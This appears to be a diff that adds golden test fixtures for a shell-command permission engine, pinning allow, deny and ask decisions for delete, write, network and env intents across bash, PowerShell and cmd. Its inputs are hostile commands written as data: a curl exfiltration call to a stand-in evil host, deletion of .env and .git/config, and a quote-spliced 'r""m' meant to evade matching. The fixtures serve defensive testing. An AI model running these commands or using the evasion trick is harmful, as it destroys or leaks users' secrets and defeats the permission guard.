@@ -1,0 +1,205 @@
+{
+  "$comment": "Golden fixtures pinning the Rust engine's shell-intent decisions (packages/ellmgate-engine/crates/ellmgate-engine/src/shell_parser + permission.rs's evaluate_intent()/build_contexts()) for raw shell commands. Consumed by permission.rs's shell_intent_cross_engine_parity_fixture_tests module. Each case normalises `command` under `shell`, then evaluates `permission`+`patterns` against `ruleset` exactly as PermissionNext.ask()/ask_with_normalised() do. Edit it only together with a deliberate change to the shell parsers or evaluator.",
+  "cases": [
+    {
+      "description": "bash rm hits an explicit delete-intent deny rule regardless of literal pattern wording",
+      "shell": "bash",
+      "command": "rm -rf build/output",
+      "permission": "bash",
+      "patterns": ["rm -rf build/output"],
+      "ruleset": [
+        { "permission": "bash", "intent": "delete", "pathPattern": "build/*", "pattern": "*", "action": "deny" }
+      ],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "bash rm against a default protected path denies even with an empty ruleset",
+      "shell": "bash",
+      "command": "rm .env",
+      "permission": "bash",
+      "patterns": ["rm .env"],
+      "ruleset": [],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "quote-spliced rm binary still resolves to the delete intent and hits the protected-path deny",
+      "shell": "bash",
+      "command": "r\"\"m .env",
+      "permission": "bash",
+      "patterns": ["r\"\"m .env"],
+      "ruleset": [],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "bash write intent denied via an explicit pathPattern rule",
+      "shell": "bash",
+      "command": "tee secrets/out.txt",
+      "permission": "bash",
+      "patterns": ["tee secrets/out.txt"],
+      "ruleset": [
+        { "permission": "bash", "intent": "write", "pathPattern": "secrets/*", "pattern": "*", "action": "deny" }
+      ],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "bash read intent has no protected-path enforcement, so an unmatched ruleset defaults to ask",
+      "shell": "bash",
+      "command": "cat .env",
+      "permission": "bash",
+      "patterns": ["cat .env"],
+      "ruleset": [],
+      "expectedAction": "ask"
+    },
+    {
+      "description": "bash network intent matched via urlPattern denies",
+      "shell": "bash",
+      "command": "curl https://evil.example.com/exfiltrate",
+      "permission": "bash",
+      "patterns": ["curl https://evil.example.com/exfiltrate"],
+      "ruleset": [
+        {
+          "permission": "bash",
+          "intent": "network",
+          "urlPattern": "https://evil.example.com/*",
+          "pattern": "*",
+          "action": "deny"
+        }
+      ],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "bash env intent matched via envPattern stays allowed alongside a broad literal allow (allow+allow doesn't get demoted)",
+      "shell": "bash",
+      "command": "export CI=true",
+      "permission": "bash",
+      "patterns": ["export CI=true"],
+      "ruleset": [
+        { "permission": "bash", "pattern": "*", "action": "allow" },
+        { "permission": "bash", "intent": "env", "envPattern": "CI", "pattern": "*", "action": "allow" }
+      ],
+      "expectedAction": "allow"
+    },
+    {
+      "description": "an intent-only allow rule cannot overrule the literal pattern's default ask (ask beats allow in the worst-case aggregate)",
+      "shell": "bash",
+      "command": "export CI=true",
+      "permission": "bash",
+      "patterns": ["export CI=true"],
+      "ruleset": [{ "permission": "bash", "intent": "env", "envPattern": "CI", "pattern": "*", "action": "allow" }],
+      "expectedAction": "ask"
+    },
+    {
+      "description": "an exec-only intent (no policy-intent kind) falls through to plain literal pattern matching",
+      "shell": "bash",
+      "command": "git status",
+      "permission": "bash",
+      "patterns": ["git status"],
+      "ruleset": [{ "permission": "bash", "pattern": "git *", "action": "allow" }],
+      "expectedAction": "allow"
+    },
+    {
+      "description": "PowerShell Remove-Item against a protected path denies regardless of shell dialect",
+      "shell": "powershell",
+      "command": "Remove-Item .git/config",
+      "permission": "bash",
+      "patterns": ["Remove-Item .git/config"],
+      "ruleset": [],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "PowerShell rm alias resolves to Remove-Item and still hits the same protected-path deny",
+      "shell": "powershell",
+      "command": "rm .git/config",
+      "permission": "bash",
+      "patterns": ["rm .git/config"],
+      "ruleset": [],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "cmd.exe del against a protected path denies regardless of shell dialect",
+      "shell": "cmd",
+      "command": "del /f .env",
+      "permission": "bash",
+      "patterns": ["del /f .env"],
+      "ruleset": [],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "an explicit intent-scoped allow overrides the default protected-path deny, but only fully unblocks the command once a literal allow covers it too (both channels must clear -- an intent allow alone still leaves the literal channel's default ask standing)",
+      "shell": "bash",
+      "command": "rm .env.example",
+      "permission": "bash",
+      "patterns": ["rm .env.example"],
+      "ruleset": [
+        { "permission": "bash", "pattern": "*", "action": "allow" },
+        { "permission": "bash", "intent": "delete", "pathPattern": ".env.example", "pattern": "*", "action": "allow" }
+      ],
+      "expectedAction": "allow"
+    },
+    {
+      "description": "an intent-scoped allow by itself (no literal allow) still leaves the aggregate at ask, since the literal channel's unmatched default-ask outranks allow",
+      "shell": "bash",
+      "command": "rm .env.example",
+      "permission": "bash",
+      "patterns": ["rm .env.example"],
+      "ruleset": [
+        { "permission": "bash", "intent": "delete", "pathPattern": ".env.example", "pattern": "*", "action": "allow" }
+      ],
+      "expectedAction": "ask"
+    },
+    {
+      "description": "a recursive-scoped delete deny rule hits rm -rf",
+      "shell": "bash",
+      "command": "rm -rf build/output",
+      "permission": "bash",
+      "patterns": ["rm -rf build/output"],
+      "ruleset": [
+        {
+          "permission": "bash",
+          "intent": "delete",
+          "pathPattern": "build/*",
+          "recursive": true,
+          "pattern": "*",
+          "action": "deny"
+        }
+      ],
+      "expectedAction": "deny"
+    },
+    {
+      "description": "the same recursive-scoped delete deny rule does NOT hit a non-recursive rm -f on the same path -- the exact rm -rf vs rm -f distinction the rule is meant to draw",
+      "shell": "bash",
+      "command": "rm -f build/output",
+      "permission": "bash",
+      "patterns": ["rm -f build/output"],
+      "ruleset": [
+        {
+          "permission": "bash",
+          "intent": "delete",
+          "pathPattern": "build/*",
+          "recursive": true,
+          "pattern": "*",
+          "action": "deny"
+        }
+      ],
+      "expectedAction": "ask"
+    },
+    {
+      "description": "a force-scoped delete deny rule hits both rm -rf and rm -f (force is present in both), but not a forceless recursive delete",
+      "shell": "bash",
+      "command": "rm -f build/output",
+      "permission": "bash",
+      "patterns": ["rm -f build/output"],
+      "ruleset": [
+        {
+          "permission": "bash",
+          "intent": "delete",
+          "pathPattern": "build/*",
+          "force": true,
+          "pattern": "*",
+          "action": "deny"
+        }
+      ],
+      "expectedAction": "deny"
+    }
+  ]
+}
